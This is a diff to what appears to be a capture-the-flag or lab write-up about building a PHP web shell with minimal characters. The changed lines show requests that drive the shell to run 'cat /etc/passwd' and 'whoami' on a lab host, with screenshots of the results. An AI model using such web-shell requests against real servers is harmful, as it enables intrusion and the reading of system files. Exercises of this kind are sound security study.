@@ -65,5 +65,7 @@ Build a PHP Web Shell with minimal "letters":
 * Inside looks like:
 <img width="882" height="99" alt="image" src="https://github.com/user-attachments/assets/f66a550f-76c1-4f65-833e-cf4fe428e997" />
 
-* Navigate to http://10.0.17.151/chal2.php?_=system&__=cat%20/etc/passwd](http://your-server/chal2.php?_=system&__=cat%20/etc/passwd)\
-* Navigate to http://10.0.17.151/chal2.php?_=system&__=whoami 
+* Navigating to http://10.0.17.151/chal2.php?_=system&__=cat%20/etc/passwd displays:
+<img width="1418" height="1069" alt="image" src="https://github.com/user-attachments/assets/b0e10df8-efdd-46c5-b8f0-331b21dbb7d6" />
+* Navigating to http://10.0.17.151/chal2.php?_=system&__=whoami displays:
+<img width="1176" height="198" alt="image" src="https://github.com/user-attachments/assets/987fb5cc-ad34-4694-8886-8d56c33fb9b9" />
